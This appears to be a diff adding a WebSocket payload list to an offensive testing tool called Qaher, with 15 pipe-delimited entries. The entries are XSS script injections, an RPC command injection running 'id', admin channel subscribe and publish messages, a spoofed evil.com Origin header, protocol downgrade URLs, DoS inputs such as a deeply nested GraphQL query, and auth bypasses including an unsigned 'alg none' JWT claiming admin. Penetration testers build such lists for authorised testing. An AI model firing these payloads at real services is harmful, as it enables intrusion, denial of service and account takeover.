@@ -1,0 +1,33 @@
+# ======================================================
+# WebSocket Attacks - WS/WSS Security Testing Payloads
+# Description: Message injection, cross-origin abuse, protocol downgrade, DoS, auth bypass
+# Count: 15 payloads
+# Usage: qaher -target ws://host/path -payload payloads/websocket.txt -type websocket
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: payload|type|vector|severity
+
+# ========== Message Injection (5) ==========
+<script>alert(1)</script>|msg_inject|xss|high
+{"message":"<script>alert(1)</script>"}|msg_inject|json_xss|high
+{"command":"id","params":[]}|msg_inject|rpc|critical
+{"method":"subscribe","topic":"admin"}|msg_inject|topic_sub|high
+{"action":"publish","channel":"admin","data":"test"}|msg_inject|channel_pub|high
+
+# ========== Cross-Origin Abuse (3) ==========
+Origin: https://evil.com|cross_origin|origin_spoof|high
+Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==|cross_origin|key_fix|medium
+Upgrade: websocket|cross_origin|upgrade_test|high
+
+# ========== Protocol Downgrade (2) ==========
+ws://target.com/|downgrade|ws_plain|high
+wss://target.com/|downgrade|wss|medium
+
+# ========== DoS / Resource Exhaustion (3) ==========
+{"data":"A".repeat(65536)}|dos|large_payload|medium
+["message1","message2","message3","message4","message5"]|dos|batch_messages|low
+{"query":"__schema{types{name fields{name type{name fields{name type{name}}}}}}}"|dos|graphql_deep|high
+
+# ========== Auth/Session Bypass (2) ==========
+{"token":"","message":"test"}|auth_bypass|empty_token|high
+{"token":"eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhZG1pbiJ9.","message":"admin"}|auth_bypass|jwt_none|critical
